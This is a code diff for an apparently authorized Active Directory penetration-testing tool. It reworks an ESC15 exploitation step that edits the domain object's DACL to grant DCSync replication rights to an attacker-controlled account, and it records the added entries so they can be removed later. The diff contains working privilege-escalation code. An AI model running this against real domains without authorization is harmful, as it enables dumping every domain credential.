@@ -539,8 +539,12 @@ async def run_esc15_schannel(config: EscConfig) -> EscResult:
             evidence={"method": "schannel", "schannel_available": False},
         )
     except SchannelBindError as exc:
+        # The domain controller did not accept the certificate over TLS. An
+        # answer of the environment, and the caller falls back to the
+        # on-behalf-of method and says so: no error banner on the terminal, the
+        # traceback stays in the trace and debug files.
         telemetry.capture_exception(exc)
-        print_exception(exception=exc)
+        print_exception(exception=exc, visible=False)
         return EscResult(
             success=False,
             esc=15,
@@ -562,9 +566,9 @@ async def run_esc15_schannel(config: EscConfig) -> EscResult:
 async def _esc15_schannel_grant_dcsync(config: EscConfig, client: Any) -> EscResult:
     """Grant DCSync to the controlled enrolling principal over the Schannel client.
 
-    Bound as the privileged target, add the GetChanges/GetChangesAll ACEs for the
-    owned enrolling principal to the domain object's DACL (vendor
-    ``MSLDAPClient.add_priv_dcsync``). The ACE is a durable AD change, so it is
+    Bound as the privileged target, add the GetChanges/GetChangesAll ACEs the
+    owned enrolling principal does not already hold to the domain object's DACL
+    (``_esc15_grant_replication_rights_exact``). The ACE is a durable AD change, so it is
     recorded in the environment-change ledger and queued for verified removal
     at exit (``manual_required`` when no credential can remove it).
     """
@@ -579,7 +583,7 @@ async def _esc15_schannel_grant_dcsync(config: EscConfig, client: Any) -> EscRes
 
     try:
         await client.get_ad_info()
-    except Exception:  # noqa: BLE001 — add_priv_dcsync falls back to its own lookup
+    except Exception:  # noqa: BLE001 — the naming context falls back to the client tree
         pass
 
     owned_dn = await _resolve_dn_over_client(client, owned_user)
@@ -594,7 +598,12 @@ async def _esc15_schannel_grant_dcsync(config: EscConfig, client: Any) -> EscRes
             evidence={"method": "schannel", "schannel_bind": "success"},
         )
 
-    ok, err = await client.add_priv_dcsync(owned_dn)
+    domain_dn = str(
+        getattr(getattr(client, "_ldapinfo", None), "distinguishedName", "")
+        or getattr(client, "_tree", "")
+        or ""
+    ).strip()
+    ok, err, grant = await _esc15_grant_replication_rights_exact(client, owned_dn, domain_dn)
     if not ok:
         return EscResult(
             success=False,
@@ -615,14 +624,17 @@ async def _esc15_schannel_grant_dcsync(config: EscConfig, client: Any) -> EscRes
     # the domain DACL itself, so the revert escalates to a stored privileged
     # credential on access denied, and lands in ``manual_required`` with the
     # native removal command when none is available.
-    domain_dn = str(getattr(client, "_tree", "") or "").strip()
-    trustee_sid = await _resolve_sid_over_client(client, owned_dn)
-    _register_esc15_dcsync_grant(
-        config,
-        owned_user=owned_user,
-        domain_dn=domain_dn,
-        trustee_sid=trustee_sid,
-    )
+    # Only the entries this grant appended are recorded; replication rights the
+    # principal already held were not written and are never removed.
+    if grant is not None and grant.to_add:
+        _register_esc15_dcsync_grant(
+            config,
+            owned_user=owned_user,
+            domain_dn=domain_dn,
+            trustee_sid=grant.trustee_sid,
+            added_aces=grant.added_records,
+            pre_trustee_aces=grant.pre_records,
+        )
 
     print_success(
         f"ESC15 method A: DCSync granted to {owned_user} via Schannel "
@@ -640,12 +652,72 @@ async def _esc15_schannel_grant_dcsync(config: EscConfig, client: Any) -> EscRes
     )
 
 
+class _ReplicationGrant:
+    """What the exact ESC15 replication grant appended, and the baseline."""
+
+    def __init__(self, trustee_sid: str, to_add: tuple, pre: tuple) -> None:
+        from adscan_internal.services import dacl_ace_identity as _ident  # noqa: PLC0415
+
+        self.trustee_sid = trustee_sid
+        self.to_add = to_add
+        self.added_records = _ident.records_from_identities(to_add)
+        self.pre_records = _ident.records_from_identities(pre)
+
+
+async def _esc15_grant_replication_rights_exact(
+    client: Any, owned_dn: str, domain_dn: str
+) -> tuple[bool, Optional[str], Optional[_ReplicationGrant]]:
+    """Append only the replication entries the principal does not already hold.
+
+    Reads the domain head's DACL over the bound client, plans the grant with the
+    exact-entry SSOT (``dacl_ace_identity.plan_grant``) and writes the DACL only
+    when something is missing. Returns ``(ok, error, grant)``; ``grant.to_add``
+    is empty when the principal already held both rights (no write, no record).
+    """
+    from winacl.dtyp.security_descriptor import SECURITY_DESCRIPTOR  # noqa: PLC0415
+
+    from adscan_internal.services import dacl_ace_identity as _ident  # noqa: PLC0415
+    from adscan_internal.services.ldap_transport_service import (  # noqa: PLC0415
+        sd_flags_dacl_client_controls,
+    )
+
+    if not domain_dn:
+        return False, "the domain's naming context is unknown", None
+    trustee_sid = str(await _resolve_sid_over_client(client, owned_dn) or "").strip().upper()
+    if not trustee_sid:
+        return False, "the controlled principal's SID could not be read", None
+    raw, err = await client.get_objectacl_by_dn(domain_dn)
+    if err is not None or not raw:
+        return False, f"the domain security descriptor could not be read: {err}", None
+    sd = SECURITY_DESCRIPTOR.from_bytes(raw)
+    if sd.Dacl is None:
+        return False, "the domain security descriptor has no DACL", None
+    plan = _ident.plan_grant(
+        list(sd.Dacl.aces), _ident.wanted_identities(_ident.RIGHT_DCSYNC, trustee_sid)
+    )
+    grant = _ReplicationGrant(trustee_sid, plan.to_add, plan.pre_trustee_aces)
+    if not plan.changes:
+        return True, None, grant
+    for identity in plan.to_add:
+        sd.Dacl.aces.append(_ident.build_ace(identity))
+    _, err = await client.modify(
+        domain_dn,
+        {"nTSecurityDescriptor": [("replace", sd.to_bytes())]},
+        sd_flags_dacl_client_controls(),
+    )
+    if err is not None:
+        return False, str(err), None
+    return True, None, grant
+
+
 def _register_esc15_dcsync_grant(
     config: EscConfig,
     *,
     owned_user: str,
     domain_dn: str,
     trustee_sid: Optional[str],
+    added_aces: Optional[list[dict[str, Any]]] = None,
+    pre_trustee_aces: Optional[list[dict[str, Any]]] = None,
 ) -> Optional[str]:
     """Record the ESC15 method A replication ACE for verified removal at exit."""
     shell = config.shell
@@ -667,6 +739,8 @@ def _register_esc15_dcsync_grant(
                     "trustee": owned_user,
                     "trustee_sid": trustee_sid or "",
                     "rights_type": "dcsync",
+                    "added_aces": list(added_aces or []),
+                    "pre_trustee_aces": list(pre_trustee_aces or []),
                     "exec_username": owned_user,
                     "executor_username": owned_user,
                     "executor_auth_domain": config.domain,
@@ -692,6 +766,8 @@ def _register_esc15_dcsync_grant(
                 "trustee": owned_user,
                 "trustee_sid": trustee_sid or "",
                 "rights_type": "dcsync",
+                "added_aces": list(added_aces or []),
+                "pre_trustee_aces": list(pre_trustee_aces or []),
                 "_ledger_change_id": change_id,
             }
         )
